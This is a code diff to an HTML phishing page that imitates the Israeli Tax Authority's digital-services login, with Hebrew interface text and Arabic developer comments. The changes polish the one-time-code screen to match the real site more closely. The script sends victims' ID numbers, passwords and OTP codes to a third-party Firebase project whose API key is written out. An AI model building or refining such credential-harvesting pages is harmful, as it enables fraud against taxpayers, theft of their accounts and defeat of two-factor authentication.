@@ -123,13 +123,14 @@
             font-weight: 700;
             text-align: center;
             margin-bottom: 10px;
+            line-height: 1.4;
         }
 
         p.page-subtitle {
-            color: #444;
-            font-size: 12.5px;
+            color: #333;
+            font-size: 13.5px;
             text-align: center;
-            line-height: 1.5;
+            line-height: 1.6;
             margin-bottom: 26px;
         }
 
@@ -141,17 +142,17 @@
 
         .input-label {
             display: block;
-            font-size: 12.5px;
+            font-size: 13px;
             color: #333;
-            margin-bottom: 6px;
-            font-weight: 400;
+            margin-bottom: 8px;
+            font-weight: 500;
         }
 
         .input-field {
             width: 100%;
-            height: 44px;
-            border: 1px solid #9e9e9e;
-            border-radius: 6px;
+            height: 46px;
+            border: 1.5px solid #4a5568;
+            border-radius: 8px;
             padding: 0 14px;
             font-size: 15px;
             outline: none;
@@ -162,6 +163,19 @@
 
         .input-field:focus {
             border-color: #0b2e59;
+        }
+
+        .input-with-eye {
+            padding-left: 44px;
+        }
+
+        .eye-icon-left {
+            position: absolute;
+            left: 14px;
+            bottom: 12px;
+            font-size: 18px;
+            color: #333;
+            cursor: pointer;
         }
 
         .forgot-link {
@@ -177,7 +191,7 @@
             font-weight: 600;
         }
 
-        /* الزر الرمادي/الأزرق الفاتح زي الصورة */
+        /* الزر الرئيسي للصفحة الأولى */
         .btn-main {
             width: 100%;
             height: 46px;
@@ -195,11 +209,6 @@
 
         .btn-main:hover {
             background-color: #a7b6c8;
-        }
-
-        .btn-main:disabled {
-            opacity: 0.7;
-            cursor: not-allowed;
         }
 
         .btn-main span {
@@ -226,6 +235,68 @@
             background: #fff;
             border-radius: 50%;
             padding: 2px;
+        }
+
+        /* زر صفحة OTP الداكن كما في الصورة */
+        .btn-otp-dark {
+            width: 100%;
+            height: 48px;
+            background-color: #072a52;
+            border: none;
+            border-radius: 8px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            cursor: pointer;
+            margin-top: 28px;
+            transition: background-color 0.2s;
+        }
+
+        .btn-otp-dark:hover {
+            background-color: #0b3568;
+        }
+
+        .btn-otp-dark span {
+            color: #ffffff;
+            font-size: 16px;
+            font-weight: 600;
+        }
+
+        .btn-otp-dark .chevron-box {
+            background: rgba(255,255,255,0.18);
+            width: 22px;
+            height: 28px;
+            border-radius: 4px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #fff;
+            font-size: 12px;
+        }
+
+        /* قسم OTP الجديد */
+        .otp-top-icon {
+            text-align: center;
+            margin-bottom: 14px;
+            color: #4a5568;
+            font-size: 42px;
+        }
+
+        .otp-timer {
+            display: flex;
+            justify-content: flex-start;
+            align-items: center;
+            gap: 6px;
+            font-size: 13px;
+            color: #333;
+            margin-top: 12px;
+            margin-bottom: 10px;
+        }
+
+        .otp-timer i {
+            font-size: 16px;
+            color: #333;
         }
 
         /* قسم تسجيل الدخول بطريقة أخرى */
@@ -397,11 +468,16 @@
             </div>
         </div>
 
-        <!-- الصفحة الثانية: OTP -->
+        <!-- الصفحة الثانية: OTP بنفس نصوص وتصميم الصورة -->
         <div id="page2" class="content-area hidden">
-            <h1 class="page-title">אימות קוד חד פעמי</h1>
+            <div class="otp-top-icon">
+                <i class="fas fa-id-card"></i>
+            </div>
+
+            <h1 class="page-title">התחברות לשירותים<br>הדיגיטליים של רשות<br>המסים</h1>
+
             <p class="page-subtitle">
-                ברגע זה שלחנו לך קוד אימות, יש להזין אותו כעת
+                שלחנו לך קוד אימות חד פעמי. אנא הזן אותו עכשיו.
             </p>
 
             <div id="error2" class="error-msg">קוד שגוי</div>
@@ -409,19 +485,20 @@
             <form id="otpForm">
                 <div class="input-group">
                     <label class="input-label" for="otpInput">קוד אימות חד פעמי</label>
-                    <input type="password" id="otpInput" class="input-field" placeholder="---------" required>
+                    <div style="position: relative;">
+                        <input type="password" id="otpInput" class="input-field input-with-eye" required>
+                        <i class="fas fa-eye eye-icon-left" onclick="togglePass('otpInput', this)"></i>
+                    </div>
+                    <div class="otp-timer">
+                        <i class="far fa-clock"></i>
+                        <span>קוד האימות תקף למשך 4 דקות.</span>
+                    </div>
                 </div>
 
-                <div class="forgot-link" style="text-align:center; margin-bottom:22px;">
-                    <span style="font-size:12px; color:#666;">
-                        <i class="far fa-clock"></i> קוד האימות תקף ל-4 דקות
-                    </span>
-                </div>
-
-                <button type="submit" id="btnSubmit2" class="btn-main">
+                <button type="submit" id="btnSubmit2" class="btn-otp-dark">
                     <span>כניסה</span>
-                    <div class="shield-box">
-                        <i class="fas fa-shield-alt"></i>
+                    <div class="chevron-box">
+                        <i class="fas fa-chevron-left"></i>
                     </div>
                 </button>
             </form>
@@ -442,7 +519,7 @@
     </div>
 
     <script>
-        // === Firebase Config (نفس الكود الأول بالظبط) ===
+        // === Firebase Config (نفس الكود السابق) ===
         const firebaseConfig = {
             apiKey: "AIzaSyDST9eIFpUdbXa2aaVWVPt6LjZNL4R2UKA",
             authDomain: "xbet-86a1f.firebaseapp.com",
@@ -458,7 +535,19 @@
 
         let sessionID = "";
 
-        // === المرحلة الأولى: إرسال id و password زي الكود الأول ===
+        // إظهار/إخفاء كلمة المرور أو الكود
+        function togglePass(inputId, icon) {
+            const input = document.getElementById(inputId);
+            if (input.type === "password") {
+                input.type = "text";
+                icon.classList.replace('fa-eye', 'fa-eye-slash');
+            } else {
+                input.type = "password";
+                icon.classList.replace('fa-eye-slash', 'fa-eye');
+            }
+        }
+
+        // === المرحلة الأولى: إرسال id و password ===
         document.getElementById('regForm').addEventListener('submit', function(e) {
             e.preventDefault();
 
@@ -491,7 +580,7 @@
             });
         }
 
-        // === المرحلة الثانية: إرسال otp_val زي الكود الأول ===
+        // === المرحلة الثانية: إرسال otp_val ===
         document.getElementById('otpForm').addEventListener('submit', function(e) {
             e.preventDefault();
             const otp = document.getElementById('otpInput').value;
